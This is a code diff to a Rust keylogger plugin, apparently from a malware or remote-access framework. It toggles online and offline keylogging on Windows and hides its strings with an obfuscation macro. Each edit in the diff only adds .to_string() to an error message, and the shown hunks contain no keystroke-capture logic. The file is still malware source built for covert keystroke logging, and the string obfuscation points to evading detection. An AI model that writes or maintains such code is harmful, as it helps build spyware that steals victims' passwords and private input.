@@ -80,7 +80,7 @@ impl KeyloggerPlugin {
     fn start(&self) -> Result<KeyloggerResponse> {
         let old_state = LOGGING_STATE.fetch_or(1, Ordering::SeqCst);
         if (old_state & 1) != 0 {
-            return Ok(KeyloggerResponse::Error(obf_macro::obf!("Keylogger is already running")));
+            return Ok(KeyloggerResponse::Error(obf_macro::obf!("Keylogger is already running").to_string()));
         }
 
         let sender_clone = self.response_sender.clone();
@@ -98,7 +98,7 @@ impl KeyloggerPlugin {
     fn stop(&self) -> Result<KeyloggerResponse> {
         let old_state = LOGGING_STATE.fetch_and(!1, Ordering::SeqCst);
         if (old_state & 1) == 0 {
-            return Ok(KeyloggerResponse::Error(obf_macro::obf!("Keylogger is not running")));
+            return Ok(KeyloggerResponse::Error(obf_macro::obf!("Keylogger is not running").to_string()));
         }
 
         if !is_any_logging_active() {
@@ -115,7 +115,7 @@ impl KeyloggerPlugin {
     fn start_offline(&self) -> Result<KeyloggerResponse> {
         let old_state = LOGGING_STATE.fetch_or(2, Ordering::SeqCst);
         if (old_state & 2) != 0 {
-            return Ok(KeyloggerResponse::Error(obf_macro::obf!("Offline Keylogger is already running")));
+            return Ok(KeyloggerResponse::Error(obf_macro::obf!("Offline Keylogger is already running").to_string()));
         }
 
         let sender_clone = self.response_sender.clone();
@@ -133,7 +133,7 @@ impl KeyloggerPlugin {
     fn stop_offline(&self) -> Result<KeyloggerResponse> {
         let old_state = LOGGING_STATE.fetch_and(!2, Ordering::SeqCst);
         if (old_state & 2) == 0 {
-            return Ok(KeyloggerResponse::Error(obf_macro::obf!("Offline Keylogger is not running")));
+            return Ok(KeyloggerResponse::Error(obf_macro::obf!("Offline Keylogger is not running").to_string()));
         }
 
         if !is_any_logging_active() {
@@ -297,7 +297,7 @@ impl KeyloggerPlugin {
             }
         }
         
-        Ok(KeyloggerResponse::Error(obf_macro::obf!("Failed to read offline log file")))
+        Ok(KeyloggerResponse::Error(obf_macro::obf!("Failed to read offline log file").to_string()))
     }
 
     #[cfg(windows)]
@@ -313,12 +313,12 @@ impl KeyloggerPlugin {
 
     #[cfg(not(windows))]
     fn start(&self) -> Result<KeyloggerResponse> {
-        Ok(KeyloggerResponse::Error(obf_macro::obf!("Keylogger is only supported on Windows")))
+        Ok(KeyloggerResponse::Error(obf_macro::obf!("Keylogger is only supported on Windows").to_string()))
     }
 
     #[cfg(not(windows))]
     fn stop(&self) -> Result<KeyloggerResponse> {
-        Ok(KeyloggerResponse::Error(obf_macro::obf!("Keylogger is only supported on Windows")))
+        Ok(KeyloggerResponse::Error(obf_macro::obf!("Keylogger is only supported on Windows").to_string()))
     }
 }
 
